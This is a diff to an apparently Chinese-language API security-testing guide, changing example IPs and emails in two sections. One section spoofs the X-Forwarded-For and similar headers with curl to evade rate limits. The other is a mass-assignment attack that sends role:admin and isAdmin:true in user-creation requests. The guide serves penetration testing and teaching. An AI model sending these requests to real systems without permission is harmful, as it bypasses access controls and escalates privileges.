@@ -269,16 +269,16 @@ done
 _使用IP头绕过_
 ```
 # X-Forwarded-For绕过
-curl -H "X-Forwarded-For: 1.2.3.4" http://target.com/api/test
-curl -H "X-Forwarded-For: 1.2.3.5" http://target.com/api/test
-curl -H "X-Forwarded-For: 1.2.3.6" http://target.com/api/test
+curl -H "X-Forwarded-For: 192.0.2.4" http://target.com/api/test
+curl -H "X-Forwarded-For: 198.51.100.5" http://target.com/api/test
+curl -H "X-Forwarded-For: 203.0.113.6" http://target.com/api/test
 
 # 其他IP头
-X-Real-IP: 1.2.3.4
-X-Originating-IP: 1.2.3.4
-X-Remote-IP: 1.2.3.4
-X-Client-IP: 1.2.3.4
-True-Client-IP: 1.2.3.4
+X-Real-IP: 192.0.2.4
+X-Originating-IP: 192.0.2.4
+X-Remote-IP: 192.0.2.4
+X-Client-IP: 192.0.2.4
+True-Client-IP: 192.0.2.4
 
 # 自动化
 for i in $(seq 1 100); do
@@ -375,14 +375,14 @@ _识别返回的字段_
 POST /api/users
 {
   "name": "test",
-  "email": "<EMAIL-REDACTED>"
+  "email": "test@test.com"
 }
 
 # 观察响应
 {
   "id": 1,
   "name": "test",
-  "email": "<EMAIL-REDACTED>",
+  "email": "test@test.com",
   "role": "user",
   "isAdmin": false,
   "createdAt": "2024-01-01"
@@ -396,21 +396,21 @@ _添加敏感字段_
 POST /api/users
 {
   "name": "test",
-  "email": "<EMAIL-REDACTED>",
+  "email": "test@test.com",
   "role": "admin"
 }
 
 # 尝试isAdmin
 {
   "name": "test",
-  "email": "<EMAIL-REDACTED>",
+  "email": "test@test.com",
   "isAdmin": true
 }
 
 # 尝试多个字段
 {
   "name": "test",
-  "email": "<EMAIL-REDACTED>",
+  "email": "test@test.com",
   "role": "admin",
   "isAdmin": true,
   "permissions": ["read", "write", "delete"]
